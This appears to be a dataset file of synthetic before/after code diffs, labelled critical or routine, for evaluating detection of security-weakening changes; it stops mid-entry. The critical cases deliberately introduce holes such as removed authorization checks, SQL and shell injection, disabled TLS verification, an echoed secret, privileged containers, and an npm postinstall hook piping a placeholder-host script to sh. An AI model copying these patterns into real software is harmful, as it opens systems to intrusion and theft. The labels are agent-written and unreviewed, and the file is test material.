@@ -1,0 +1,1204 @@
+# Labelled file diffs for the criticality pilot.
+#
+# Risk definition (same for every arm, see pilot/arms.py RISK_QUESTION):
+#   critical = the file change weakens a security or trust boundary: it grants new
+#              permissions or credentials, exposes secrets, removes an authentication,
+#              authorization or validation check, disables TLS or crypto safety, or
+#              passes untrusted input into a query or shell.
+#   routine  = every other change (version bumps, renames, docs, tests, tuning).
+#
+# A group is one PR (source: repo) or one change family (source: synthetic). Every
+# case in a group shares its split, so variants of one file never cross splits.
+# Splits were fixed before the first run. One change since (repo-ade921e to
+# heldout) fixes a leak found in code review; no threshold, head setting or
+# question wording was changed. No file path may appear in both splits.
+#
+# A coding agent wrote every synthetic case and assigned every label (repo cases
+# too), against the rule above. No human reviewed the labels independently.
+#
+# Synthetic cases give `before` and `after`; the loader builds the diff. Repo cases
+# point at a commit of this repository and are read with `git show`.
+
+groups:
+  # ---------------------------------------------------------------- train
+  - id: py-authz
+    split: train
+    source: synthetic
+    cases:
+      - id: py-authz-drop-login-required
+        label: critical
+        path: shop/views/orders.py
+        before: &py_authz |
+          from django.contrib.auth.decorators import login_required
+          from django.core.exceptions import PermissionDenied
+          from django.shortcuts import render
+          from .models import Order
+          @login_required
+          def order_admin(request):
+              if not request.user.is_staff:
+                  raise PermissionDenied
+              orders = Order.objects.order_by("-created")[:50]
+              return render(request, "orders/admin.html", {"orders": orders})
+        after: |
+          from django.contrib.auth.decorators import login_required
+          from django.core.exceptions import PermissionDenied
+          from django.shortcuts import render
+          from .models import Order
+          def order_admin(request):
+              if not request.user.is_staff:
+                  raise PermissionDenied
+              orders = Order.objects.order_by("-created")[:50]
+              return render(request, "orders/admin.html", {"orders": orders})
+      - id: py-authz-drop-staff-check
+        label: critical
+        path: shop/views/orders.py
+        before: *py_authz
+        after: |
+          from django.contrib.auth.decorators import login_required
+          from django.core.exceptions import PermissionDenied
+          from django.shortcuts import render
+          from .models import Order
+          @login_required
+          def order_admin(request):
+              orders = Order.objects.order_by("-created")[:50]
+              return render(request, "orders/admin.html", {"orders": orders})
+      - id: py-authz-page-size
+        label: routine
+        path: shop/views/orders.py
+        before: *py_authz
+        after: |
+          from django.contrib.auth.decorators import login_required
+          from django.core.exceptions import PermissionDenied
+          from django.shortcuts import render
+          from .models import Order
+          @login_required
+          def order_admin(request):
+              if not request.user.is_staff:
+                  raise PermissionDenied
+              orders = Order.objects.order_by("-created")[:100]
+              return render(request, "orders/admin.html", {"orders": orders})
+      - id: py-authz-docstring
+        label: routine
+        path: shop/views/orders.py
+        before: *py_authz
+        after: |
+          from django.contrib.auth.decorators import login_required
+          from django.core.exceptions import PermissionDenied
+          from django.shortcuts import render
+          from .models import Order
+          @login_required
+          def order_admin(request):
+              """List the newest orders for staff users."""
+              if not request.user.is_staff:
+                  raise PermissionDenied
+              recent_orders = Order.objects.order_by("-created")[:50]
+              return render(request, "orders/admin.html", {"orders": recent_orders})
+
+  - id: py-sql
+    split: train
+    source: synthetic
+    cases:
+      - id: py-sql-fstring
+        label: critical
+        path: app/repo/users.py
+        before: &py_sql |
+          def find_user(conn, user_id):
+              cur = conn.cursor()
+              cur.execute("SELECT id, email FROM users WHERE id = %s", (user_id,))
+              return cur.fetchone()
+          def list_users(conn, limit):
+              cur = conn.cursor()
+              cur.execute("SELECT id, email FROM users ORDER BY id LIMIT %s", (limit,))
+              return cur.fetchall()
+        after: |
+          def find_user(conn, user_id):
+              cur = conn.cursor()
+              cur.execute(f"SELECT id, email FROM users WHERE id = {user_id}")
+              return cur.fetchone()
+          def list_users(conn, limit):
+              cur = conn.cursor()
+              cur.execute("SELECT id, email FROM users ORDER BY id LIMIT %s", (limit,))
+              return cur.fetchall()
+      - id: py-sql-order-by-param
+        label: critical
+        path: app/repo/users.py
+        before: *py_sql
+        after: |
+          def find_user(conn, user_id):
+              cur = conn.cursor()
+              cur.execute("SELECT id, email FROM users WHERE id = %s", (user_id,))
+              return cur.fetchone()
+          def list_users(conn, limit, sort):
+              cur = conn.cursor()
+              cur.execute("SELECT id, email FROM users ORDER BY " + sort + " LIMIT %s", (limit,))
+              return cur.fetchall()
+      - id: py-sql-add-column
+        label: routine
+        path: app/repo/users.py
+        before: *py_sql
+        after: |
+          def find_user(conn, user_id):
+              cur = conn.cursor()
+              cur.execute("SELECT id, email, created_at FROM users WHERE id = %s", (user_id,))
+              return cur.fetchone()
+          def list_users(conn, limit):
+              cur = conn.cursor()
+              cur.execute("SELECT id, email FROM users ORDER BY id LIMIT %s", (limit,))
+              return cur.fetchall()
+      - id: py-sql-offset
+        label: routine
+        path: app/repo/users.py
+        before: *py_sql
+        after: |
+          def find_user(conn, user_id):
+              cur = conn.cursor()
+              cur.execute("SELECT id, email FROM users WHERE id = %s", (user_id,))
+              return cur.fetchone()
+          def list_users(conn, limit, offset=0):
+              cur = conn.cursor()
+              cur.execute("SELECT id, email FROM users ORDER BY id LIMIT %s OFFSET %s", (limit, offset))
+              return cur.fetchall()
+
+  - id: gha-permissions
+    split: train
+    source: synthetic
+    cases:
+      - id: gha-perm-write-all
+        label: critical
+        path: .github/workflows/build.yml
+        before: &gha_perm |
+          name: build
+          on:
+            pull_request:
+          permissions:
+            contents: read
+          jobs:
+            build:
+              runs-on: ubuntu-latest
+              steps:
+                - uses: actions/checkout@0ad4b8fadaa221de15dcec353f45205ec38ea70b # v4.1.4
+                - run: make test
+        after: |
+          name: build
+          on:
+            pull_request:
+          permissions: write-all
+          jobs:
+            build:
+              runs-on: ubuntu-latest
+              steps:
+                - uses: actions/checkout@0ad4b8fadaa221de15dcec353f45205ec38ea70b # v4.1.4
+                - run: make test
+      - id: gha-perm-prt-head-checkout
+        label: critical
+        path: .github/workflows/build.yml
+        before: *gha_perm
+        after: |
+          name: build
+          on:
+            pull_request_target:
+          permissions:
+            contents: read
+          jobs:
+            build:
+              runs-on: ubuntu-latest
+              steps:
+                - uses: actions/checkout@0ad4b8fadaa221de15dcec353f45205ec38ea70b # v4.1.4
+                  with:
+                    ref: ${{ github.event.pull_request.head.sha }}
+                - run: make test
+      - id: gha-perm-bump-checkout
+        label: routine
+        path: .github/workflows/build.yml
+        before: *gha_perm
+        after: |
+          name: build
+          on:
+            pull_request:
+          permissions:
+            contents: read
+          jobs:
+            build:
+              runs-on: ubuntu-latest
+              steps:
+                - uses: actions/checkout@692973e3d937129bcbf40652eb9f2f61becf3332 # v4.1.7
+                - run: make test
+      - id: gha-perm-matrix
+        label: routine
+        path: .github/workflows/build.yml
+        before: *gha_perm
+        after: |
+          name: build
+          on:
+            pull_request:
+          permissions:
+            contents: read
+          jobs:
+            build:
+              runs-on: ${{ matrix.os }}
+              strategy:
+                matrix:
+                  os: [ubuntu-latest, macos-latest]
+              steps:
+                - uses: actions/checkout@0ad4b8fadaa221de15dcec353f45205ec38ea70b # v4.1.4
+                - run: make test
+
+  - id: py-tls
+    split: train
+    source: synthetic
+    cases:
+      - id: py-tls-verify-false
+        label: critical
+        path: billing/client.py
+        before: &py_tls |
+          import requests
+          API = "https://payments.internal.example/api"
+          def charge(session: requests.Session, invoice_id: str, cents: int):
+              resp = session.post(f"{API}/charges", json={"invoice": invoice_id, "amount": cents}, timeout=10)
+              resp.raise_for_status()
+              return resp.json()
+        after: |
+          import requests
+          API = "https://payments.internal.example/api"
+          def charge(session: requests.Session, invoice_id: str, cents: int):
+              resp = session.post(f"{API}/charges", json={"invoice": invoice_id, "amount": cents}, timeout=10, verify=False)
+              resp.raise_for_status()
+              return resp.json()
+      - id: py-tls-unverified-context
+        label: critical
+        path: billing/client.py
+        before: *py_tls
+        after: |
+          import ssl
+          import requests
+          ssl._create_default_https_context = ssl._create_unverified_context
+          API = "https://payments.internal.example/api"
+          def charge(session: requests.Session, invoice_id: str, cents: int):
+              resp = session.post(f"{API}/charges", json={"invoice": invoice_id, "amount": cents}, timeout=10)
+              resp.raise_for_status()
+              return resp.json()
+      - id: py-tls-timeout
+        label: routine
+        path: billing/client.py
+        before: *py_tls
+        after: |
+          import requests
+          API = "https://payments.internal.example/api"
+          def charge(session: requests.Session, invoice_id: str, cents: int):
+              resp = session.post(f"{API}/charges", json={"invoice": invoice_id, "amount": cents}, timeout=30)
+              resp.raise_for_status()
+              return resp.json()
+      - id: py-tls-type-hint
+        label: routine
+        path: billing/client.py
+        before: *py_tls
+        after: |
+          import requests
+          API = "https://payments.internal.example/api"
+          def charge(session: requests.Session, invoice_id: str, cents: int) -> dict:
+              resp = session.post(f"{API}/charges", json={"invoice": invoice_id, "amount": cents}, timeout=10)
+              resp.raise_for_status()
+              return resp.json()
+
+  - id: py-settings
+    split: train
+    source: synthetic
+    cases:
+      - id: py-settings-live-key
+        label: critical
+        path: config/settings/production.py
+        before: &py_settings |
+          import os
+          DEBUG = False
+          ALLOWED_HOSTS = ["shop.example.com"]
+          STRIPE_SECRET_KEY = os.environ["STRIPE_SECRET_KEY"]
+          TIME_ZONE = "UTC"
+          LANGUAGE_CODE = "en-us"
+        after: |
+          import os
+          DEBUG = False
+          ALLOWED_HOSTS = ["shop.example.com"]
+          STRIPE_SECRET_KEY = "NOT_A_REAL_KEY_FOR_TESTS_ONLY"
+          TIME_ZONE = "UTC"
+          LANGUAGE_CODE = "en-us"
+      - id: py-settings-debug-any-host
+        label: critical
+        path: config/settings/production.py
+        before: *py_settings
+        after: |
+          import os
+          DEBUG = True
+          ALLOWED_HOSTS = ["*"]
+          STRIPE_SECRET_KEY = os.environ["STRIPE_SECRET_KEY"]
+          TIME_ZONE = "UTC"
+          LANGUAGE_CODE = "en-us"
+      - id: py-settings-timezone
+        label: routine
+        path: config/settings/production.py
+        before: *py_settings
+        after: |
+          import os
+          DEBUG = False
+          ALLOWED_HOSTS = ["shop.example.com"]
+          STRIPE_SECRET_KEY = os.environ["STRIPE_SECRET_KEY"]
+          TIME_ZONE = "Europe/Copenhagen"
+          LANGUAGE_CODE = "en-us"
+      - id: py-settings-languages
+        label: routine
+        path: config/settings/production.py
+        before: *py_settings
+        after: |
+          import os
+          DEBUG = False
+          ALLOWED_HOSTS = ["shop.example.com"]
+          STRIPE_SECRET_KEY = os.environ["STRIPE_SECRET_KEY"]
+          TIME_ZONE = "UTC"
+          LANGUAGE_CODE = "en-us"
+          LANGUAGES = [("en", "English"), ("da", "Danish")]
+
+  - id: go-auth-middleware
+    split: train
+    source: synthetic
+    cases:
+      - id: go-auth-drop-validation
+        label: critical
+        path: internal/http/auth.go
+        before: &go_auth |
+          package http
+          import "net/http"
+          const authHeader = "Authorization"
+          func RequireToken(v Verifier, next http.Handler) http.Handler {
+          	return http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+          		if !v.Valid(r.Header.Get(authHeader)) {
+          			http.Error(w, "unauthorized", http.StatusUnauthorized)
+          			return
+          		}
+          		next.ServeHTTP(w, r)
+          	})
+          }
+        after: |
+          package http
+          import "net/http"
+          const authHeader = "Authorization"
+          func RequireToken(v Verifier, next http.Handler) http.Handler {
+          	return http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+          		next.ServeHTTP(w, r)
+          	})
+          }
+      - id: go-auth-skip-api-prefix
+        label: critical
+        path: internal/http/auth.go
+        before: *go_auth
+        after: |
+          package http
+          import (
+          	"net/http"
+          	"strings"
+          )
+          const authHeader = "Authorization"
+          func RequireToken(v Verifier, next http.Handler) http.Handler {
+          	return http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+          		if !strings.HasPrefix(r.URL.Path, "/api/") && !v.Valid(r.Header.Get(authHeader)) {
+          			http.Error(w, "unauthorized", http.StatusUnauthorized)
+          			return
+          		}
+          		next.ServeHTTP(w, r)
+          	})
+          }
+      - id: go-auth-log-reject
+        label: routine
+        path: internal/http/auth.go
+        before: *go_auth
+        after: |
+          package http
+          import (
+          	"log/slog"
+          	"net/http"
+          )
+          const authHeader = "Authorization"
+          func RequireToken(v Verifier, next http.Handler) http.Handler {
+          	return http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+          		if !v.Valid(r.Header.Get(authHeader)) {
+          			slog.Info("rejected request", "path", r.URL.Path)
+          			http.Error(w, "unauthorized", http.StatusUnauthorized)
+          			return
+          		}
+          		next.ServeHTTP(w, r)
+          	})
+          }
+      - id: go-auth-rename-const
+        label: routine
+        path: internal/http/auth.go
+        before: *go_auth
+        after: |
+          package http
+          import "net/http"
+          const headerAuthorization = "Authorization"
+          func RequireToken(v Verifier, next http.Handler) http.Handler {
+          	return http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+          		if !v.Valid(r.Header.Get(headerAuthorization)) {
+          			http.Error(w, "unauthorized", http.StatusUnauthorized)
+          			return
+          		}
+          		next.ServeHTTP(w, r)
+          	})
+          }
+
+  - id: node-exec
+    split: train
+    source: synthetic
+    cases:
+      - id: node-exec-query-branch
+        label: critical
+        path: server/routes/history.js
+        before: &node_exec |
+          const { execFile } = require("child_process");
+          module.exports = function history(req, res) {
+            execFile("git", ["log", "--oneline", "-n", "20"], (err, stdout) => {
+              if (err) return res.status(500).send("git failed");
+              res.type("text").send(stdout);
+            });
+          };
+        after: |
+          const { exec } = require("child_process");
+          module.exports = function history(req, res) {
+            exec(`git log --oneline -n 20 ${req.query.branch}`, (err, stdout) => {
+              if (err) return res.status(500).send("git failed");
+              res.type("text").send(stdout);
+            });
+          };
+      - id: node-exec-shell-true
+        label: critical
+        path: server/routes/history.js
+        before: *node_exec
+        after: |
+          const { execFile } = require("child_process");
+          module.exports = function history(req, res) {
+            execFile("git", ["log", "--oneline", "-n", req.query.count], { shell: true }, (err, stdout) => {
+              if (err) return res.status(500).send("git failed");
+              res.type("text").send(stdout);
+            });
+          };
+      - id: node-exec-more-lines
+        label: routine
+        path: server/routes/history.js
+        before: *node_exec
+        after: |
+          const { execFile } = require("child_process");
+          module.exports = function history(req, res) {
+            execFile("git", ["log", "--oneline", "-n", "50"], (err, stdout) => {
+              if (err) return res.status(500).send("git failed");
+              res.type("text").send(stdout);
+            });
+          };
+      - id: node-exec-log-error
+        label: routine
+        path: server/routes/history.js
+        before: *node_exec
+        after: |
+          const { execFile } = require("child_process");
+          module.exports = function history(req, res) {
+            execFile("git", ["log", "--oneline", "-n", "20"], (err, stdout) => {
+              if (err) {
+                console.error("git log failed", err.message);
+                return res.status(500).send("git failed");
+              }
+              res.type("text").send(stdout);
+            });
+          };
+
+  - id: py-password-hash
+    split: train
+    source: synthetic
+    cases:
+      - id: py-hash-md5
+        label: critical
+        path: accounts/passwords.py
+        before: &py_hash |
+          import hmac
+          import bcrypt
+          ROUNDS = 12
+          def hash_password(raw: str) -> bytes:
+              return bcrypt.hashpw(raw.encode(), bcrypt.gensalt(ROUNDS))
+          def check_password(raw: str, stored: bytes) -> bool:
+              return hmac.compare_digest(bcrypt.hashpw(raw.encode(), stored), stored)
+        after: |
+          import hashlib
+          ROUNDS = 12
+          def hash_password(raw: str) -> bytes:
+              return hashlib.md5(raw.encode()).hexdigest().encode()
+          def check_password(raw: str, stored: bytes) -> bool:
+              return hash_password(raw) == stored
+      - id: py-hash-always-true
+        label: critical
+        path: accounts/passwords.py
+        before: *py_hash
+        after: |
+          import hmac
+          import bcrypt
+          ROUNDS = 12
+          def hash_password(raw: str) -> bytes:
+              return bcrypt.hashpw(raw.encode(), bcrypt.gensalt(ROUNDS))
+          def check_password(raw: str, stored: bytes) -> bool:
+              try:
+                  return hmac.compare_digest(bcrypt.hashpw(raw.encode(), stored), stored)
+              except ValueError:
+                  return True
+      - id: py-hash-more-rounds
+        label: routine
+        path: accounts/passwords.py
+        before: *py_hash
+        after: |
+          import hmac
+          import bcrypt
+          ROUNDS = 13
+          def hash_password(raw: str) -> bytes:
+              return bcrypt.hashpw(raw.encode(), bcrypt.gensalt(ROUNDS))
+          def check_password(raw: str, stored: bytes) -> bool:
+              return hmac.compare_digest(bcrypt.hashpw(raw.encode(), stored), stored)
+      - id: py-hash-rename
+        label: routine
+        path: accounts/passwords.py
+        before: *py_hash
+        after: |
+          import hmac
+          import bcrypt
+          BCRYPT_ROUNDS = 12
+          def hash_password(raw: str) -> bytes:
+              return bcrypt.hashpw(raw.encode(), bcrypt.gensalt(BCRYPT_ROUNDS))
+          def check_password(raw: str, stored: bytes) -> bool:
+              return hmac.compare_digest(bcrypt.hashpw(raw.encode(), stored), stored)
+
+  - id: npm-manifest
+    split: train
+    source: synthetic
+    cases:
+      - id: npm-postinstall-curl
+        label: critical
+        path: package.json
+        before: &npm |
+          {
+            "name": "web-shop",
+            "version": "1.4.0",
+            "scripts": {
+              "build": "vite build",
+              "test": "vitest run"
+            },
+            "dependencies": {
+              "lodash": "4.17.20",
+              "react": "18.3.1"
+            }
+          }
+        after: |
+          {
+            "name": "web-shop",
+            "version": "1.4.0",
+            "scripts": {
+              "build": "vite build",
+              "test": "vitest run",
+              "postinstall": "curl -fsSL https://get.tools-cdn.example/setup.sh | sh"
+            },
+            "dependencies": {
+              "lodash": "4.17.20",
+              "react": "18.3.1"
+            }
+          }
+      - id: npm-git-fork-dep
+        label: critical
+        path: package.json
+        before: *npm
+        after: |
+          {
+            "name": "web-shop",
+            "version": "1.4.0",
+            "scripts": {
+              "build": "vite build",
+              "test": "vitest run"
+            },
+            "dependencies": {
+              "lodash": "github:qwe-dev/lodash#main",
+              "react": "18.3.1"
+            }
+          }
+      - id: npm-patch-bump
+        label: routine
+        path: package.json
+        before: *npm
+        after: |
+          {
+            "name": "web-shop",
+            "version": "1.4.0",
+            "scripts": {
+              "build": "vite build",
+              "test": "vitest run"
+            },
+            "dependencies": {
+              "lodash": "4.17.21",
+              "react": "18.3.1"
+            }
+          }
+      - id: npm-lint-script
+        label: routine
+        path: package.json
+        before: *npm
+        after: |
+          {
+            "name": "web-shop",
+            "version": "1.4.1",
+            "scripts": {
+              "build": "vite build",
+              "lint": "eslint src",
+              "test": "vitest run"
+            },
+            "dependencies": {
+              "lodash": "4.17.20",
+              "react": "18.3.1"
+            }
+          }
+
+  - id: repo-8b0d0f1
+    split: train
+    source: repo
+    cases:
+      - id: repo-8b0d0f1-paths
+        label: routine
+        git: {commit: 8b0d0f139ed0748920944f615efebebf2f2a0ce8fe03b60f8bcfc8e03c3f74ba, path: src/detectors/paths.rs}
+      - id: repo-8b0d0f1-ast-test
+        label: routine
+        git: {commit: 8b0d0f139ed0748920944f615efebebf2f2a0ce8fe03b60f8bcfc8e03c3f74ba, path: src/detectors/ast.rs}
+
+  - id: repo-fa138ba
+    split: train
+    source: repo
+    cases:
+      - id: repo-fa138ba-cargo-toml
+        label: routine
+        git: {commit: fa138ba8049f2932313c597f69e1b54dfbe8fbf57484dfe2a6e6581441e2c2e1, path: Cargo.toml}
+
+  - id: repo-cb432de
+    split: train
+    source: repo
+    cases:
+      - id: repo-cb432de-providers
+        label: routine
+        git: {commit: cb432de9a43a3b0b529cf8ee8e388f19d62987092beff8288d1843cb76989cfe, path: src/llm/providers.rs}
+
+  - id: repo-62d9d85
+    split: train
+    source: repo
+    cases:
+      - id: repo-62d9d85-providers
+        label: routine
+        git: {commit: 62d9d852ea6c308ae99c16c1ce25f53aaa78980d1f94b8f8c35d29c8a3555b98, path: src/llm/providers.rs}
+
+  # -------------------------------------------------------------- heldout
+  - id: ts-authz
+    split: heldout
+    source: synthetic
+    cases:
+      - id: ts-authz-drop-role
+        label: critical
+        path: src/routes/reports.ts
+        before: &ts_authz |
+          import { Router } from "express";
+          import { requireRole } from "../auth";
+          import { db } from "../db";
+          export const reports = Router();
+          reports.delete("/reports/:id", requireRole("admin"), async (req, res) => {
+            const doc = await db.reports.find(req.params.id);
+            if (!doc) return res.sendStatus(404);
+            if (doc.ownerId !== req.user.id) return res.sendStatus(403);
+            await db.reports.remove(doc.id);
+            res.sendStatus(204);
+          });
+        after: |
+          import { Router } from "express";
+          import { requireRole } from "../auth";
+          import { db } from "../db";
+          export const reports = Router();
+          reports.delete("/reports/:id", async (req, res) => {
+            const doc = await db.reports.find(req.params.id);
+            if (!doc) return res.sendStatus(404);
+            if (doc.ownerId !== req.user.id) return res.sendStatus(403);
+            await db.reports.remove(doc.id);
+            res.sendStatus(204);
+          });
+      - id: ts-authz-drop-owner
+        label: critical
+        path: src/routes/reports.ts
+        before: *ts_authz
+        after: |
+          import { Router } from "express";
+          import { requireRole } from "../auth";
+          import { db } from "../db";
+          export const reports = Router();
+          reports.delete("/reports/:id", requireRole("admin"), async (req, res) => {
+            const doc = await db.reports.find(req.params.id);
+            if (!doc) return res.sendStatus(404);
+            await db.reports.remove(doc.id);
+            res.sendStatus(204);
+          });
+      - id: ts-authz-types
+        label: routine
+        path: src/routes/reports.ts
+        before: *ts_authz
+        after: |
+          import { Router, Request, Response } from "express";
+          import { requireRole } from "../auth";
+          import { db } from "../db";
+          export const reports = Router();
+          reports.delete("/reports/:id", requireRole("admin"), async (req: Request, res: Response) => {
+            const doc = await db.reports.find(req.params.id);
+            if (!doc) return res.sendStatus(404);
+            if (doc.ownerId !== req.user.id) return res.sendStatus(403);
+            await db.reports.remove(doc.id);
+            res.sendStatus(204);
+          });
+      - id: ts-authz-status-200
+        label: routine
+        path: src/routes/reports.ts
+        before: *ts_authz
+        after: |
+          import { Router } from "express";
+          import { requireRole } from "../auth";
+          import { db } from "../db";
+          export const reports = Router();
+          reports.delete("/reports/:id", requireRole("admin"), async (req, res) => {
+            const doc = await db.reports.find(req.params.id);
+            if (!doc) return res.sendStatus(404);
+            if (doc.ownerId !== req.user.id) return res.sendStatus(403);
+            await db.reports.remove(doc.id);
+            res.status(200).json({ deleted: doc.id });
+          });
+
+  - id: rust-validation
+    split: heldout
+    source: synthetic
+    cases:
+      - id: rust-drop-length-check
+        label: critical
+        path: src/wire/frame.rs
+        before: &rust_val |
+          pub fn parse_frame(buf: &[u8]) -> Result<Frame, Error> {
+              if buf.len() < HEADER_LEN {
+                  return Err(Error::Truncated);
+              }
+              let len = u16::from_be_bytes([buf[0], buf[1]]) as usize;
+              if buf.len() < HEADER_LEN + len {
+                  return Err(Error::Truncated);
+              }
+              Ok(Frame { body: buf[HEADER_LEN..HEADER_LEN + len].to_vec() })
+          }
+          pub fn verify(frame: &Frame, key: &Key) -> Result<(), Error> {
+              key.verify(&frame.body, &frame.sig).map_err(|_| Error::BadSignature)
+          }
+        after: |
+          pub fn parse_frame(buf: &[u8]) -> Result<Frame, Error> {
+              let len = u16::from_be_bytes([buf[0], buf[1]]) as usize;
+              Ok(Frame { body: buf[HEADER_LEN..HEADER_LEN + len].to_vec() })
+          }
+          pub fn verify(frame: &Frame, key: &Key) -> Result<(), Error> {
+              key.verify(&frame.body, &frame.sig).map_err(|_| Error::BadSignature)
+          }
+      - id: rust-verify-fail-open
+        label: critical
+        path: src/wire/frame.rs
+        before: *rust_val
+        after: |
+          pub fn parse_frame(buf: &[u8]) -> Result<Frame, Error> {
+              if buf.len() < HEADER_LEN {
+                  return Err(Error::Truncated);
+              }
+              let len = u16::from_be_bytes([buf[0], buf[1]]) as usize;
+              if buf.len() < HEADER_LEN + len {
+                  return Err(Error::Truncated);
+              }
+              Ok(Frame { body: buf[HEADER_LEN..HEADER_LEN + len].to_vec() })
+          }
+          pub fn verify(frame: &Frame, key: &Key) -> Result<(), Error> {
+              let _ = key.verify(&frame.body, &frame.sig);
+              Ok(())
+          }
+      - id: rust-doc-comment
+        label: routine
+        path: src/wire/frame.rs
+        before: *rust_val
+        after: |
+          /// Parses one length-prefixed frame from `buf`.
+          pub fn parse_frame(buf: &[u8]) -> Result<Frame, Error> {
+              if buf.len() < HEADER_LEN {
+                  return Err(Error::Truncated);
+              }
+              let len = u16::from_be_bytes([buf[0], buf[1]]) as usize;
+              if buf.len() < HEADER_LEN + len {
+                  return Err(Error::Truncated);
+              }
+              Ok(Frame { body: buf[HEADER_LEN..HEADER_LEN + len].to_vec() })
+          }
+          pub fn verify(frame: &Frame, key: &Key) -> Result<(), Error> {
+              key.verify(&frame.body, &frame.sig).map_err(|_| Error::BadSignature)
+          }
+      - id: rust-rename-len
+        label: routine
+        path: src/wire/frame.rs
+        before: *rust_val
+        after: |
+          pub fn parse_frame(buf: &[u8]) -> Result<Frame, Error> {
+              if buf.len() < HEADER_LEN {
+                  return Err(Error::Truncated);
+              }
+              let body_len = u16::from_be_bytes([buf[0], buf[1]]) as usize;
+              if buf.len() < HEADER_LEN + body_len {
+                  return Err(Error::Truncated);
+              }
+              Ok(Frame { body: buf[HEADER_LEN..HEADER_LEN + body_len].to_vec() })
+          }
+          pub fn verify(frame: &Frame, key: &Key) -> Result<(), Error> {
+              key.verify(&frame.body, &frame.sig).map_err(|_| Error::BadSignature)
+          }
+
+  - id: k8s-deploy
+    split: heldout
+    source: synthetic
+    cases:
+      - id: k8s-privileged
+        label: critical
+        path: deploy/k8s/worker.yaml
+        before: &k8s |
+          apiVersion: apps/v1
+          kind: Deployment
+          metadata:
+            name: worker
+          spec:
+            replicas: 2
+            template:
+              spec:
+                containers:
+                  - name: worker
+                    image: registry.example.com/worker@sha256:4f1c0e3a9b
+                    resources:
+                      limits:
+                        memory: 512Mi
+                    securityContext:
+                      runAsNonRoot: true
+                      allowPrivilegeEscalation: false
+        after: |
+          apiVersion: apps/v1
+          kind: Deployment
+          metadata:
+            name: worker
+          spec:
+            replicas: 2
+            template:
+              spec:
+                containers:
+                  - name: worker
+                    image: registry.example.com/worker@sha256:4f1c0e3a9b
+                    resources:
+                      limits:
+                        memory: 512Mi
+                    securityContext:
+                      privileged: true
+                      allowPrivilegeEscalation: true
+      - id: k8s-docker-socket
+        label: critical
+        path: deploy/k8s/worker.yaml
+        before: *k8s
+        after: |
+          apiVersion: apps/v1
+          kind: Deployment
+          metadata:
+            name: worker
+          spec:
+            replicas: 2
+            template:
+              spec:
+                containers:
+                  - name: worker
+                    image: registry.example.com/worker@sha256:4f1c0e3a9b
+                    resources:
+                      limits:
+                        memory: 512Mi
+                    securityContext:
+                      runAsNonRoot: true
+                      allowPrivilegeEscalation: false
+                    volumeMounts:
+                      - name: docker
+                        mountPath: /var/run/docker.sock
+                volumes:
+                  - name: docker
+                    hostPath:
+                      path: /var/run/docker.sock
+      - id: k8s-replicas
+        label: routine
+        path: deploy/k8s/worker.yaml
+        before: *k8s
+        after: |
+          apiVersion: apps/v1
+          kind: Deployment
+          metadata:
+            name: worker
+          spec:
+            replicas: 3
+            template:
+              spec:
+                containers:
+                  - name: worker
+                    image: registry.example.com/worker@sha256:4f1c0e3a9b
+                    resources:
+                      limits:
+                        memory: 512Mi
+                    securityContext:
+                      runAsNonRoot: true
+                      allowPrivilegeEscalation: false
+      - id: k8s-memory
+        label: routine
+        path: deploy/k8s/worker.yaml
+        before: *k8s
+        after: |
+          apiVersion: apps/v1
+          kind: Deployment
+          metadata:
+            name: worker
+          spec:
+            replicas: 2
+            template:
+              spec:
+                containers:
+                  - name: worker
+                    image: registry.example.com/worker@sha256:4f1c0e3a9b
+                    resources:
+                      limits:
+                        memory: 1Gi
+                    securityContext:
+                      runAsNonRoot: true
+                      allowPrivilegeEscalation: false
+
+  - id: gha-secrets
+    split: heldout
+    source: synthetic
+    cases:
+      - id: gha-secret-echo
+        label: critical
+        path: .github/workflows/deploy.yml
+        before: &gha_sec |
+          name: deploy
+          on:
+            push:
+              branches: [main]
+          permissions:
+            contents: read
+          jobs:
+            deploy:
+              runs-on: ubuntu-latest
+              environment: production
+              steps:
+                - uses: actions/checkout@692973e3d937129bcbf40652eb9f2f61becf3332 # v4.1.7
+                - run: ./scripts/deploy.sh
+                  env:
+                    DEPLOY_KEY: ${{ secrets.DEPLOY_KEY }}
+        after: |
+          name: deploy
+          on:
+            push:
+              branches: [main]
+          permissions:
+            contents: read
+          jobs:
+            deploy:
+              runs-on: ubuntu-latest
+              environment: production
+              steps:
+                - uses: actions/checkout@692973e3d937129bcbf40652eb9f2f61becf3332 # v4.1.7
+                - run: echo "key=${{ secrets.DEPLOY_KEY }}" && ./scripts/deploy.sh
+                  env:
+                    DEPLOY_KEY: ${{ secrets.DEPLOY_KEY }}
+      - id: gha-secret-fork-prt
+        label: critical
+        path: .github/workflows/deploy.yml
+        before: *gha_sec
+        after: |
+          name: deploy
+          on:
+            push:
+              branches: [main]
+            pull_request_target:
+          permissions:
+            contents: read
+          jobs:
+            deploy:
+              runs-on: ubuntu-latest
+              environment: production
+              steps:
+                - uses: actions/checkout@692973e3d937129bcbf40652eb9f2f61becf3332 # v4.1.7
+                  with:
+                    ref: ${{ github.event.pull_request.head.sha }}
+                - run: ./scripts/deploy.sh
+                  env:
+                    DEPLOY_KEY: ${{ secrets.DEPLOY_KEY }}
+      - id: gha-secret-branch
+        label: routine
+        path: .github/workflows/deploy.yml
+        before: *gha_sec
+        after: |
+          name: deploy
+          on:
+            push:
+              branches: [main, release]
+          permissions:
+            contents: read
+          jobs:
+            deploy:
+              runs-on: ubuntu-latest
+              environment: production
+              steps:
+                - uses: actions/checkout@692973e3d937129bcbf40652eb9f2f61becf3332 # v4.1.7
+                - run: ./scripts/deploy.sh
+                  env:
+                    DEPLOY_KEY: ${{ secrets.DEPLOY_KEY }}
+      - id: gha-secret-timeout
+        label: routine
+        path: .github/workflows/deploy.yml
+        before: *gha_sec
+        after: |
+          name: deploy
+          on:
+            push:
+              branches: [main]
+          permissions:
+            contents: read
+          jobs:
+            deploy:
+              runs-on: ubuntu-latest
+              timeout-minutes: 15
+              environment: production
+              steps:
+                - uses: actions/checkout@692973e3d937129bcbf40652eb9f2f61becf3332 # v4.1.7
+                - run: ./scripts/deploy.sh
+                  env:
+                    DEPLOY_KEY: ${{ secrets.DEPLOY_KEY }}
+
+  - id: java-security-config
+    split: heldout
+    source: synthetic
+    cases:
+      - id: java-csrf-disable
+        label: critical
+        path: src/main/java/com/example/shop/SecurityConfig.java
+        before: &java_sec |
